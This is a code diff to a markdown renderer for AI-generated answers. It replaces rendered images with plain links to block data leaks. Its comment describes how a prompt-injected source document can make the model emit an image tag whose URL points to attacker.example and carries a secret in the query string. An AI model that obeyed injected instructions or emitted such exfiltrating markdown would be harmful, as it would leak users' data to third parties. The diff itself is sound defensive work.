@@ -107,7 +107,21 @@ function Link({ node: _node, children, ...rest }: MdProps) {
   )
 }
 
-const COMPONENTS = { sup: Sup, div: Div, table: Table, a: Link } as Components
+/* Model output is untrusted: the answer is built from documents, and a
+   prompt-injected one can ask for `![](https://attacker.example/?q=<secret>)`.
+   A rendered <img> fetches that URL with no click, which is a data leak
+   (P1-10). So an image becomes a plain link that loads nothing until the
+   user opens it. The CSP in vercel.json (img-src 'self') is the second layer. */
+function ImageAsLink({ src, alt }: MdProps & { src?: string; alt?: string }) {
+  if (!src) return null
+  return (
+    <a href={src} target="_blank" rel="noopener noreferrer nofollow" data-blocked-image>
+      [image: {alt || 'untitled'}]
+    </a>
+  )
+}
+
+const COMPONENTS = { sup: Sup, div: Div, table: Table, a: Link, img: ImageAsLink } as Components
 
 /* Depends on `text` alone. Everything interactive arrives by context, so a
    completed answer is parsed exactly once no matter how many times the user
